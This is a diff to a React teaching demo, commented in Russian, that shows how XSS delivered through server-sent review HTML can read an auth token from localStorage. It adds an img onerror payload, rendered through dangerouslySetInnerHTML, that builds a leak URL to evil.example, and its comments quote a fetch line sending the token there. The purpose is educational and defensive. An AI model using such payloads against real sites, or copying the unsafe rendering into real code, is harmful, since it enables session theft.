@@ -22,7 +22,7 @@
     import.meta.env — переменные окружения Vite: подставляются в код при
                    сборке (Блок 1.12, п. 4).
 */
-import { useState } from 'react';
+import { useEffect, useState } from 'react';
 import './lab.css';
 
 // Токен демо-магазина. Настоящий живёт до истечения срока и ничего не
@@ -37,31 +37,43 @@ const TOKEN_PETR = 'demo-token-petr';
 // Проблема: после входа токен кладут в localStorage — он переживает
 // перезагрузку, и код сам прикладывает его к запросам:
 //   localStorage.setItem('demo15-token', 'demo-token-anna');
-// Пока на странице выполняется только ваш код, это удобно. Но если в
-// разметку попал чужой скрипт (XSS, demo 01), он оказывается в том же
-// origin — и читает то же хранилище одной строкой:
-//   localStorage.getItem('demo15-token'); // 'demo-token-anna'
-// Решение: посмотреть, как это выглядит. Кнопка «Войти» кладёт токен,
-// кнопка «Выполнить код XSS» делает ровно то, что сделал бы чужой скрипт:
+// «В мой компонент никто не залезет» — верно: чужой код приходит не в
+// ваш файл, а данными. Отзыв к товару пришёл с сервера строкой HTML, и
+// компонент вывел его как HTML (demo 01, п. 2). Браузер выполнил его как
+// ваш код — в том же origin, с доступом к тому же хранилищу:
+//   <img src="x" onerror="…здесь чужой скрипт…">
+// Решение: посмотреть, что делает такой onerror, добравшись до токена.
+// Кнопки: «Войти» кладёт токен, «Показать отзыв» выводит отзыв как HTML,
+// чужой код сам собирает адрес утечки и сообщает о себе событием.
+const REVIEW_FROM_SERVER = `<img src="x" onerror="window.dispatchEvent(new CustomEvent('demo15-steal', { detail: 'https://evil.example/steal?t=' + (localStorage.getItem('demo15-token') ?? 'нет-токена') }))">`;
+
 function TokenTheft() {
   const [stored, setStored] = useState<string | null>(null);
-  const [stolen, setStolen] = useState<string | null>(null);
+  const [leak, setLeak] = useState<string | null>(null);
+  const [shown, setShown] = useState(false);
+
+  // Чужой скрипт не знает про React: он сообщает о себе обычным событием
+  // на window, а компонент слушает и показывает, что получилось.
+  useEffect(() => {
+    function onSteal(event: Event) {
+      setLeak((event as CustomEvent<string>).detail);
+    }
+    window.addEventListener('demo15-steal', onSteal);
+    return () => window.removeEventListener('demo15-steal', onSteal);
+  }, []);
 
   function login() {
     localStorage.setItem(TOKEN_KEY, TOKEN_ANNA);
     setStored(localStorage.getItem(TOKEN_KEY));
-    setStolen(null);
-  }
-
-  function runXss() {
-    // То же, что выполнил бы чужой скрипт: читает хранилище страницы
-    setStolen(localStorage.getItem(TOKEN_KEY));
+    setLeak(null);
+    setShown(false);
   }
 
   function logout() {
     localStorage.removeItem(TOKEN_KEY);
     setStored(null);
-    setStolen(null);
+    setLeak(null);
+    setShown(false);
   }
 
   return (
@@ -70,8 +82,12 @@ function TokenTheft() {
         <button className="lab__button" type="button" onClick={login}>
           Войти
         </button>
-        <button className="lab__button" type="button" onClick={runXss}>
-          Выполнить код XSS
+        <button
+          className="lab__button"
+          type="button"
+          onClick={() => setShown(true)}
+        >
+          Показать отзыв
         </button>
         <button className="lab__button" type="button" onClick={logout}>
           Выйти
@@ -80,21 +96,28 @@ function TokenTheft() {
       <p className="lab__message">
         localStorage[{TOKEN_KEY}] = {stored ?? 'пусто'}
       </p>
-      <p className="lab__message">
-        Прочитал чужой скрипт:{' '}
-        {stolen === null
-          ? 'ничего — токена в хранилище нет'
-          : `украдено «${stolen}»`}
-      </p>
+      {shown && (
+        <div className="lab__page">
+          <p className="lab__message">Отзыв с сервера — выведен как HTML:</p>
+          <div dangerouslySetInnerHTML={{ __html: REVIEW_FROM_SERVER }} />
+        </div>
+      )}
+      {leak !== null && (
+        <p className="lab__message">→ чужой скрипт собрал адрес: {leak}</p>
+      )}
     </div>
   );
 }
 // Разбор:
-//   localStorage — общий склад на весь origin, а не личный ящик кода:
-//     право читать есть у каждого скрипта, который выполнится на
-//     странице, — и у вашего, и у внедрённого;
-//   настоящий XSS не вернёт значение в консоль, а отправит его на чужой
-//     сервер: fetch('https://evil.example/steal?t=' + токен);
+//   в ваш компонент никто не залезает: чужой код приходит данными —
+//     отзывом с HTML, полем из CMS, значением из адреса. Страница сама
+//     вставит их в DOM (demo 01, п. 2), и браузер выполнит их как ваш код;
+//   выполнившись, чужой код оказывается в том же origin и видит то же
+//     хранилище: localStorage — общий склад, право читать есть у каждого
+//     скрипта на странице;
+//   настоящий XSS не печатает токен на экране, а отправляет на чужой
+//     сервер — адрес виден под отзывом:
+//       fetch('https://evil.example/steal?t=' + токен);
 //   поэтому «положу токен в localStorage, но аккуратно» не работает:
 //     аккуратность кода не мешает чужому коду прочитать хранилище.
 // Запомнить: XSS + токен в JS-доступном месте = токен утёк.
@@ -316,9 +339,11 @@ export default function TokensAndSecretsDemo() {
           1. Токен в localStorage читает любой скрипт
         </h2>
         <p className="lesson__text">
-          Нажмите «Войти», затем «Выполнить код XSS» — вторая кнопка делает
-          ровно то, что делает чужой скрипт на странице: одна строка чтения из
-          localStorage.
+          Чужой скрипт не появляется в вашем компоненте из ниоткуда: его
+          присылают данными. Отзыв пришёл с сервера строкой HTML, компонент
+          вывел его как HTML (demo 01, п. 2) — и браузер выполнил его как ваш
+          код, в том же origin. Нажмите «Войти», затем «Показать отзыв»: тот же
+          localStorage читает уже не ваша строка.
         </p>
         <div className="lesson__example">
           <TokenTheft />
